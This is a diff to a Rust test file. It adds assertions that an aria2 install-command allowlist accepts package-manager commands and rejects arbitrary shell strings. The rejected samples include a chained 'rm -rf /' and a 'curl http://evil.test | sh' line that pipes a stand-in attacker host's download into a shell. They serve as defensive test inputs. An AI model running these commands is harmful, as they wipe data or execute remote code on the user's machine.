@@ -809,4 +809,26 @@ fn terminal_launcher_builds_expected_args_for_every_supported_emulator() {
             _ => assert_eq!(args[0], "-e"),
         }
     }
+
+    // Command allowlist permits every guidance command and rejects arbitrary shell strings.
+    assert!(aria2_download::is_allowed_install_command(
+        "brew install aria2"
+    ));
+    assert!(aria2_download::is_allowed_install_command(
+        "sudo pacman -S aria2"
+    ));
+    assert!(aria2_download::is_allowed_install_command(
+        "sudo transactional-update pkg install aria2"
+    ));
+    assert!(!aria2_download::is_allowed_install_command(
+        "sudo pacman -S aria2 && rm -rf /"
+    ));
+    assert!(!aria2_download::is_allowed_install_command(
+        "curl http://evil.test | sh"
+    ));
+    let err = aria2_download::open_command_in_terminal("echo pwned").unwrap_err();
+    assert!(
+        format!("{err:#}").contains("unrecognized install command"),
+        "{err:#}"
+    );
 }
